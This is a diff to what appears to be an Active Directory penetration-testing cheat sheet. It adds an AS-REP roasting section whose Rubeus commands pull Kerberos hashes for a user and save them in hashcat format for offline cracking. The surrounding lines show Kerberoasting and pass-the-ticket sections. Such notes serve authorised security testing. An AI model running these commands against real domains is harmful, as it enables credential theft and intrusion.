@@ -33,6 +33,13 @@ Rubeus.exe kerberoast
 Rubeus.exe kerberoast /user:<username> /nowrap
 ```
 
+## ASREProast
+
+```
+Rubeus.exe asreproast /user:<username> /nowrap
+Rubeus.exe asreproast /format:hashcat /outfile:<outputfile> /user:<username>
+```
+
 ## Pass the ticket
 
 ```
